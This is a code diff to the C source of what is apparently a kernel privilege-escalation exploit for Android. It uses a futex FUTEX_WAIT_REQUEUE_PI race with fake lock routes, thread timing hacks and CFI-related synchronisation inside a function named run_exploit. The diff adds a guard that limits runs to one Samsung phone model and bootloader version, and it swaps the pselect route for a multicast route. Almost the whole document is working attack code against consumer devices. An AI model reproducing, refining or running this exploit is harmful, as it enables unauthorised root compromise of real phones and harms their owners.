@@ -1,4 +1,5 @@
 #include "common.h"
+#include <sys/system_properties.h>
 
 uint32_t f_wait;
 uint32_t f_pi_target;
@@ -17,6 +18,25 @@ atomic_int main_route_delay_usec;
 atomic_int pipe_prepare_request;
 atomic_int pipe_prepare_done;
 int memfd_leak;
+
+static int target_profile_matches(void) {
+  char model[PROP_VALUE_MAX] = {0};
+  char bootloader[PROP_VALUE_MAX] = {0};
+  int model_len = __system_property_get("ro.product.model", model);
+  int bootloader_len = __system_property_get("ro.bootloader", bootloader);
+  if (model_len <= 0 || bootloader_len <= 0) {
+    pr_error("target guard: model/bootloader properties unavailable\n");
+    return 0;
+  }
+  if (strcmp(model, "SM-G986U1") != 0 ||
+      strcmp(bootloader, "G986U1UESCHYC1") != 0) {
+    pr_error("target guard refused model=%s bootloader=%s\n",
+             model, bootloader);
+    return 0;
+  }
+  pr_info("target guard matched model=%s bootloader=%s\n", model, bootloader);
+  return 1;
+}
 
 void *waiter_thread(void *arg __attribute__((unused))) {
   disable_rseq_for_thread();
@@ -40,7 +60,7 @@ void *waiter_thread(void *arg __attribute__((unused))) {
   atomic_store(&waiter_waiting, 1);
   futex_op(&f_wait, FUTEX_WAIT_REQUEUE_PI, 0, &timeout, &f_pi_target, 0);
 
-  do_pselect_fake_lock_route();
+  do_mcast_fake_lock_route();
   atomic_store(&route_done, 1);
 
   futex_op(&f_pi_chain, FUTEX_UNLOCK_PI, 0, NULL, NULL, 0);
@@ -104,8 +124,24 @@ void *consumer_thread(void *arg __attribute__((unused))) {
         }
         atomic_fetch_add(&consumer_calls, 1);
         int consumer_nice = PSELECT_CONSUMER_NICE;
+        if (atomic_load(&cfi_stamp_active)) {
+          int spin = 0;
+          while (!atomic_load(&cfi_stamp_ready) && spin++ < 10000000) {
+            __asm__ volatile("yield" ::: "memory");
+          }
+          if (!atomic_load(&cfi_stamp_ready)) {
+            atomic_store(&punch_consume_go, 0);
+            atomic_store(&cfi_consume_done, 1);
+            break;
+          }
+          atomic_store(&cfi_stamp_hold, 1);
+          usleep(2000);
+        }
         errno = 0;
         long sched_ret = sched_setattr_tid(tid, consumer_nice);
+        if (atomic_load(&cfi_stamp_active)) {
+          atomic_store(&cfi_consume_done, 1);
+        }
         if (sched_ret == 0) {
           atomic_fetch_add(&consumer_success, 1);
         }
@@ -135,6 +171,10 @@ void reset_main_route_state(void) {
   atomic_store(&punch_consume_stop, 0);
   atomic_store(&consumer_calls, 0);
   atomic_store(&consumer_success, 0);
+  atomic_store(&cfi_stamp_active, 0);
+  atomic_store(&cfi_stamp_hold, 0);
+  atomic_store(&cfi_stamp_ready, 0);
+  atomic_store(&cfi_consume_done, 0);
   atomic_store(&main_route_delay_usec, PSELECT_ENTER_DELAY_USEC);
   atomic_store(&pipe_prepare_request, 0);
   atomic_store(&pipe_prepare_done, 0);
@@ -177,6 +217,9 @@ int run_exploit(int argc, char **argv) {
   set_unbuffer();
   set_limit();
   log_startup_context();
+  if (!target_profile_matches()) {
+    return 2;
+  }
   init_ashmem_path();
 
   pin_to_core(CORE);
@@ -208,3 +251,4 @@ int run_exploit(int argc, char **argv) {
   sleep(5);
   return 0;
 }
+
